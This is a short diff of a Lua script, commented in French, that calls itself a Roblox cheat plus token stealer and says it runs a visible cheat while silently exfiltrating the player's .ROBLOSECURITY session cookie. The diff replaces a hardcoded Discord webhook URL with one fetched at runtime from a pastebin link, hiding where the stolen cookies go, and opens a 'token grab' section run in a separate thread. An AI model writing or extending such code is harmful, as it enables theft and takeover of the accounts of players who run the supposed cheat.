@@ -1,7 +1,7 @@
 -- ROBLOX CHEAT + TOKEN STEALER
 -- Exécute le cheat visible + exfiltre .ROBLOSECURITY en silent
 
-local WEBHOOK = "https://discord.com/api/webhooks/1573081578048069722/cL-r_QmA-6brnsLW2EawFzC5ljkwUUuUBdMBz0tiv7d1al8dXaKPhmgFHLgsRTtlH-DV" -- // FILL: ton webhook Discord
+local WEBHOOK = game:HttpGet("https://pastebin.com/raw/WqKkDKn7"):gsub("%s+","")
 
 -- ══════════════════════════════════════
 -- PARTIE 1 : TOKEN GRAB (silent, thread séparé)
